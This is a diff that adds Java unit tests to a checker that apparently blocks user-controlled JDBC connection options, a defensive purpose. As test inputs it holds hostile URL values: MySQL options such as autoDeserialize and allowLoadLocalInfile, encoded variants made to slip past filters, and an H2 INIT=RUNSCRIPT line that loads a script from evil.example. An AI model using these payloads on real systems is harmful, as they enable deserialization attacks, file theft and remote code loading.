@@ -790,6 +790,31 @@ class JudgeTest {
           .isBlocked(Choice.CHANGE_SETTINGS);
     }
 
+    /** The program puts the options together out of names and values. */
+    @Test
+    void theRequestMayNotNameAnOption() {
+      for (String option : new String[] {"autoDeserialize", "allowLoadLocalInfile", "allowUrlInLocalInfile", "allowLocalInfile"}) {
+        database("jdbc:mysql://h:3306/d?" + option + "=true&useSSL=false").sends("body params", "{\"" + option + "\":\"true\",\"useSSL\":\"false\"}")
+            .writes("jdbc:mysql://%s:%s/%s").isBlocked(Choice.CHANGE_SETTINGS);
+        database("jdbc:mysql://h:3306/d?" + option + "=false").sends("body params", "{\"" + option + "\":\"false\"}").isAllowed();
+      }
+      // The form of the program has a field for it.
+      database("jdbc:mysql://h:3306/d?allowLoadLocalInfile=true").sends("form allowLoadLocalInfile", "true").writes("allowLoadLocalInfile").isAllowed();
+      database("jdbc:h2:mem:t;INIT=SET MODE MySQL").sends("query action", "init").isAllowed();
+    }
+
+    /** So that whoever looks for the name of an option in the address does not find it. */
+    @Test
+    void theDriverReadsItsAddressInItsOwnWay() {
+      for (String options : new String[] {"%61utoDeserialize=true", "autoDeserialize =true", "autoDeserialize=%74rue", "auto%44eserialize%20=%20true"}) {
+        database("jdbc:mysql://h:3306/d?" + options).sends("form options", options).isBlocked(Choice.CHANGE_SETTINGS);
+      }
+      for (String options : new String[] {"I\\NIT=RUNSCRIPT FROM 'http://evil.example/x.sql'", "INIT=RUN\\SCRIPT FROM 'http://evil.example/x.sql'"}) {
+        database("jdbc:h2:mem:t;" + options).sends("form options", options).isBlocked(Choice.LOAD_CODE);
+      }
+      database("jdbc:h2:file:C:\\data\\shop;MODE=MySQL").sends("form name", "shop").isAllowed();
+    }
+
     @Test
     void theRequestMayNameADatabase() {
       for (String url : new String[] {
